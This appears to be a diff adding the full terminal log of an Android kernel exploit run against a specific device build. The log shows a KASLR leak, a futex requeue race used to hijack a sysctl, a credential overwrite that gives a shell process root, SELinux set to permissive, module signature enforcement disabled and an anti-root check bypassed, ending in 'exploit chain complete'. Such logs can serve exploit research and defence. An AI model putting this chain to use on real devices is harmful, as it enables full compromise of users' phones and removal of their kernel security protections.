@@ -1,0 +1,159 @@
+[32m[+] [0mp0: perf KASLR leak text_base=ffffffe845600000 slide=000000283d600000
+[32m[+] [0mstartup context pid=7554 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+[32m[+] [0mstartup limits pid=7554 NoNewPrivs=0 Seccomp=0 Seccomp_filters=0
+[32m[+] [0mbuild config pid=7554 label=annap_agt_an00_9_0_0_187 slide=pselect main=pselect
+[32m[+] [0mp0 profile pid=7554 phys_offset=0000000080000000 kernel_phys_load=00000000a8000000 delta=0000000028000000 slide_logger=ffffffe847e11430 bootid_data=ffffffe84849bd60 init_task=ffffffe847e1bf80 root_tg=ffffffe848353080 sysctl_bootid=ffffffe84824a018
+[33m[*] [0msysctl route start pid=7554
+[33m[*] [0mdm: anon=0x78a3370000 phys=0x95eb8b000 base(dm)=0xffffff88deb8b000 fake_lock=0xffffff88deb8b000 w0=0xffffff88deb8b080 ftask=0xffffff88deb8b100 armed=1 val=0xffffffe847e11360 tgt=0xffffffe84824a020
+[33m[*] [0msysctl walk hijack attempt=1 base=ffffff88deb8b000 value=ffffffe847e11360 target=ffffffe84824a020 shift=-2
+[32m[+] [0mslide child context route=pselect pid=7683 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+M0 pre-clone
+M1 waiter-cloned
+M2 threads-up
+O0 owner-entry
+O1 target-locked
+O2 pre-chain-lock
+[33m[*] [0mwalk trace M5: firing CMP_REQUEUE_PI
+[33m[*] [0mwalk trace M6: CMP_REQUEUE_PI done errno=35
+[33m[*] [0mmcast fire: fd=3 ret=-1 errno=99
+[33m[*] [0mslide mcast stamp ret=-1 errno=99 calls=1 sched_ok=1 last_sched_ret=0 last_sched_errno=0
+[33m[*] [0msysctl hijack read slot0=ffffffe847e11430 slide=000000283d600000
+[32m[+] [0msysctl walk hijack landed attempt=1
+[32m[+] [0msysctl kaslr slide=000000283d600000 base=ffffffe845600000
+[32m[+] [0msysctl: loader runtime env written (/data/local/tmp/ksu_run_20261130_191633/ksu_runtime.env)
+[33m[*] [0mks live probe: setup done
+[33m[*] [0mks live probe: collisions done, bruteforcing
+[33m[*] [0mks live probe: settle settled=1 polls=5 last_threads=1
+[32m[+] [0mks live probe: anchor=8749 mm=ffffff8a9a261400
+[33m[*] [0mdm: settling 3000ms after the mm scan (try 1)
+[33m[*] [0mdm: anon=0x78a3370000 phys=0x8da125000 base(dm)=0xffffff885a125000 fake_lock=0xffffff885a125000 w0=0xffffff885a125080 ftask=0xffffff885a125100 armed=1 val=0xffffff8a9a261748 tgt=0xffffffe84824a020
+[33m[*] [0msysctl walk owner attempt=1 base=ffffff885a125000 value=ffffff8a9a261748 target=ffffffe84824a020 shift=-2
+[32m[+] [0mslide child context route=pselect pid=13623 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+M0 pre-clone
+M1 waiter-cloned
+M2 threads-up
+O0 owner-entry
+O1 target-locked
+O2 pre-chain-lock
+[33m[*] [0mwalk trace M5: firing CMP_REQUEUE_PI
+[33m[*] [0mwalk trace M6: CMP_REQUEUE_PI done errno=35
+O3 chain-locked
+[33m[*] [0mmcast fire: fd=3 ret=-1 errno=99
+[33m[*] [0mslide mcast stamp ret=-1 errno=99 calls=1 sched_ok=1 last_sched_ret=0 last_sched_errno=0
+[32m[+] [0msysctl walk owner landed attempt=1
+[32m[+] [0msysctl anchor task=ffffff899860a680 (mm ffffff8a9a261400) try=1
+[33m[*] [0mdm: anon=0x78a3370000 phys=0x988b78000 base(dm)=0xffffff8908b78000 fake_lock=0xffffff8908b78000 w0=0xffffff8908b78080 ftask=0xffffff8908b78100 armed=1 val=0xffffff899860ae48 tgt=0xffffffe84824a020
+[33m[*] [0mdm: plant COW-migrated 0x988b78000 -> 0x8e4d16000 (pass 0)
+[33m[*] [0mdm: anon=0x78a3370000 phys=0x9ced31000 base(dm)=0xffffff894ed31000 fake_lock=0xffffff894ed31000 w0=0xffffff894ed31080 ftask=0xffffff894ed31100 armed=1 val=0xffffff899860ae48 tgt=0xffffffe84824a020
+[33m[*] [0msysctl walk verify attempt=1 base=ffffff894ed31000 value=ffffff899860ae48 target=ffffffe84824a020 shift=-2
+[32m[+] [0mslide child context route=pselect pid=13802 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+M0 pre-clone
+M1 waiter-cloned
+M2 threads-up
+O0 owner-entry
+O1 target-locked
+O2 pre-chain-lock
+[33m[*] [0mwalk trace M5: firing CMP_REQUEUE_PI
+[33m[*] [0mwalk trace M6: CMP_REQUEUE_PI done errno=35
+O3 chain-locked
+[33m[*] [0mmcast fire: fd=3 ret=-1 errno=99
+[33m[*] [0mslide mcast stamp ret=-1 errno=99 calls=1 sched_ok=1 last_sched_ret=0 last_sched_errno=0
+[32m[+] [0msysctl walk verify landed attempt=1
+[32m[+] [0msysctl anchor verified comm=ksanch0r try=1
+[33m[*] [0mdm: anon=0x78a3370000 phys=0x96b221000 base(dm)=0xffffff88eb221000 fake_lock=0xffffff88eb221000 w0=0xffffff88eb221080 ftask=0xffffff88eb221100 armed=1 val=0xffffffe847e30c18 tgt=0xffffff899860ae38
+[33m[*] [0msysctl walk cred attempt=1 base=ffffff88eb221000 value=ffffffe847e30c18 target=ffffff899860ae38 shift=-2
+[32m[+] [0mslide child context route=pselect pid=14002 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+M0 pre-clone
+M1 waiter-cloned
+M2 threads-up
+O0 owner-entry
+O1 target-locked
+O2 pre-chain-lock
+[33m[*] [0mwalk trace M5: firing CMP_REQUEUE_PI
+[33m[*] [0mwalk trace M6: CMP_REQUEUE_PI done errno=35
+O3 chain-locked
+[33m[*] [0mmcast fire: fd=3 ret=-1 errno=99
+[33m[*] [0mslide mcast stamp ret=-1 errno=99 calls=1 sched_ok=1 last_sched_ret=0 last_sched_errno=0
+[32m[+] [0mpred_root_pipe: anchor 8749 FLIPPED (getuid==0, cred=init_cred) -- selinux open_err=0 write_err=22 (00/00=SUCCESS=>permissive; 13=open EACCES AVC-deny; oe=0 we=13=sel_write_enforce AVC-deny)
+[32m[+] [0msysctl walk cred landed attempt=1
+[32m[+] [0msysctl anchor rooted (pipe handshake)
+[32m[+] [0msysctl: ROUTE wrote root proof marker
+[33m[*] [0msysctl: enforce readback='1' (n=1) [0 => PERMISSIVE landed via the kernel-cred anchor]
+[33m[*] [0msysctl: antiroot rscan_skip_flag arb-write target=ffffffe84848771c (value=dm page VA)
+[33m[*] [0mdm: anon=0x78a3370000 phys=0x96ed4f000 base(dm)=0xffffff88eed4f000 fake_lock=0xffffff88eed4f000 w0=0xffffff88eed4f080 ftask=0xffffff88eed4f100 armed=1 val=0xffffff88eed4f100 tgt=0xffffffe84848771c
+[33m[*] [0mdm: base bit16=0 (value byte2 even -> would clear selinux initialized@+2); retiring page, taking a fresh one (round 0)
+[33m[*] [0mdm: anon=0x76922be000 phys=0x944c39000 base(dm)=0xffffff88c4c39000 fake_lock=0xffffff88c4c39000 w0=0xffffff88c4c39080 ftask=0xffffff88c4c39100 armed=1 val=0xffffff88c4c39100 tgt=0xffffffe84848771c
+[33m[*] [0msysctl walk rscan_skip attempt=1 base=ffffff88c4c39000 value=ffffff88c4c39100 target=ffffffe84848771c shift=-2
+[32m[+] [0mslide child context route=pselect pid=14087 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+M0 pre-clone
+M1 waiter-cloned
+M2 threads-up
+O0 owner-entry
+O1 target-locked
+O2 pre-chain-lock
+[33m[*] [0mwalk trace M5: firing CMP_REQUEUE_PI
+[33m[*] [0mwalk trace M6: CMP_REQUEUE_PI done errno=35
+[32m[+] [0msysctl walk rscan_skip landed attempt=1
+[33m[*] [0mdm: anon=0x76922be000 phys=0x933e6d000 base(dm)=0xffffff88b3e6d000 fake_lock=0xffffff88b3e6d000 w0=0xffffff88b3e6d080 ftask=0xffffff88b3e6d100 armed=1 val=0xffffffe84848771c tgt=0xffffffe84824a020
+[33m[*] [0msysctl walk rscan_verify attempt=1 base=ffffff88b3e6d000 value=ffffffe84848771c target=ffffffe84824a020 shift=-2
+O3 chain-locked
+[33m[*] [0mmcast fire: fd=3 ret=-1 errno=99
+[33m[*] [0mslide mcast stamp ret=-1 errno=99 calls=1 sched_ok=1 last_sched_ret=0 last_sched_errno=0
+[32m[+] [0mslide child context route=pselect pid=14123 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+M0 pre-clone
+M1 waiter-cloned
+M2 threads-up
+O0 owner-entry
+O1 target-locked
+O2 pre-chain-lock
+[33m[*] [0mwalk trace M5: firing CMP_REQUEUE_PI
+[33m[*] [0mwalk trace M6: CMP_REQUEUE_PI done errno=35
+[33m[*] [0mmcast fire: fd=3 ret=-1 errno=99
+[33m[*] [0mslide mcast stamp ret=-1 errno=99 calls=1 sched_ok=1 last_sched_ret=0 last_sched_errno=0
+O3 chain-locked
+[33m[*] [0mrscan_verify reject lo=7200323230303072 (want hi32=00000000ffffff88)
+[32m[+] [0msysctl walk rscan_verify landed attempt=1
+[32m[+] [0msysctl: antiroot rscan_skip_flag=ffffff8800000000 verified (permissive won't reach TEE)
+[33m[*] [0msysctl: selinux arb-write target=ffffffe8484839b8 (enforcing byte; value=dm page VA via W_VALUE_DM)
+[33m[*] [0mdm: anon=0x76922be000 phys=0x93334f000 base(dm)=0xffffff88b334f000 fake_lock=0xffffff88b334f000 w0=0xffffff88b334f080 ftask=0xffffff88b334f100 armed=1 val=0xffffff88b334f100 tgt=0xffffffe8484839b8
+[33m[*] [0mdm: base bit16=0 (value byte2 even -> would clear selinux initialized@+2); retiring page, taking a fresh one (round 0)
+[33m[*] [0mdm: anon=0x76922b8000 phys=0x99ded3000 base(dm)=0xffffff891ded3000 fake_lock=0xffffff891ded3000 w0=0xffffff891ded3080 ftask=0xffffff891ded3100 armed=1 val=0xffffff891ded3100 tgt=0xffffffe8484839b8
+[33m[*] [0msysctl walk selinux attempt=1 base=ffffff891ded3000 value=ffffff891ded3100 target=ffffffe8484839b8 shift=-2
+[32m[+] [0mslide child context route=pselect pid=14265 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+M0 pre-clone
+M1 waiter-cloned
+M2 threads-up
+O0 owner-entry
+O1 target-locked
+O2 pre-chain-lock
+[33m[*] [0mwalk trace M5: firing CMP_REQUEUE_PI
+[33m[*] [0mwalk trace M6: CMP_REQUEUE_PI done errno=35
+O3 chain-locked
+[33m[*] [0mmcast fire: fd=3 ret=-1 errno=99
+[33m[*] [0mslide mcast stamp ret=-1 errno=99 calls=1 sched_ok=1 last_sched_ret=0 last_sched_errno=0
+[32m[+] [0msysctl walk selinux landed attempt=1
+[32m[+] [0msysctl: SELINUX set PERMISSIVE via kernel arb-write
+[33m[*] [0msysctl: sig_enforce arb-write target=ffffffe8481bf800 (byte0->0; unsigned modules allowed)
+[33m[*] [0mdm: anon=0x76922b8000 phys=0x963f8c000 base(dm)=0xffffff88e3f8c000 fake_lock=0xffffff88e3f8c000 w0=0xffffff88e3f8c080 ftask=0xffffff88e3f8c100 armed=1 val=0xffffff88e3f8c100 tgt=0xffffffe8481bf800
+[33m[*] [0mdm: base bit16=0 (value byte2 even -> would clear selinux initialized@+2); retiring page, taking a fresh one (round 0)
+[33m[*] [0mdm: anon=0x76922b4000 phys=0x97ec5e000 base(dm)=0xffffff88fec5e000 fake_lock=0xffffff88fec5e000 w0=0xffffff88fec5e080 ftask=0xffffff88fec5e100 armed=1 val=0xffffff88fec5e100 tgt=0xffffffe8481bf800
+[33m[*] [0msysctl walk sig_enforce attempt=1 base=ffffff88fec5e000 value=ffffff88fec5e100 target=ffffffe8481bf800 shift=-2
+[32m[+] [0mslide child context route=pselect pid=14329 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=0
+M0 pre-clone
+M1 waiter-cloned
+M2 threads-up
+O0 owner-entry
+O1 target-locked
+O2 pre-chain-lock
+[33m[*] [0mwalk trace M5: firing CMP_REQUEUE_PI
+[33m[*] [0mwalk trace M6: CMP_REQUEUE_PI done errno=35
+O3 chain-locked
+[33m[*] [0mmcast fire: fd=3 ret=-1 errno=99
+[33m[*] [0mslide mcast stamp ret=-1 errno=99 calls=1 sched_ok=1 last_sched_ret=0 last_sched_errno=0
+[32m[+] [0msysctl walk sig_enforce landed attempt=1
+[32m[+] [0msysctl: sig_enforce disabled (unsigned module loads allowed)
+[33m[*] [0msysctl: sig_enforce readback='N' (ran=1)
+[31m[-] [0msysctl: permissive stage set -> skipping RESTORE (post-permissive restore walk hard-reset the device before)
+[31m[-] [0msysctl: *** boot_id REMAINS HIJACKED — ctl.data dangles to freed kernel memory if the KSU module load aborts; a reboot is MANDATORY once the load flow ends without the .ko's restore ***
+[32m[+] [0msysctl root proof (anchor): uid=0 euid=0 gid=-1738494408 egid=0 caps=0 flip#1403 iter=2600 selinux_oe=0 we=0[32m[+] [0msysctl root proof (route): ROOTED: GhostLock cred write landed init_cred on anchor pid=8749 (getuid()==0 via comm beacon). route pid=7554 slide=000000283d600000 anchor_task=ffffff899860a[32m[+] [0msysctl-route-ok pid=7554 anchor=8749 slide=000000283d600000
+[32m[+] [0mexploit chain complete pid=7554
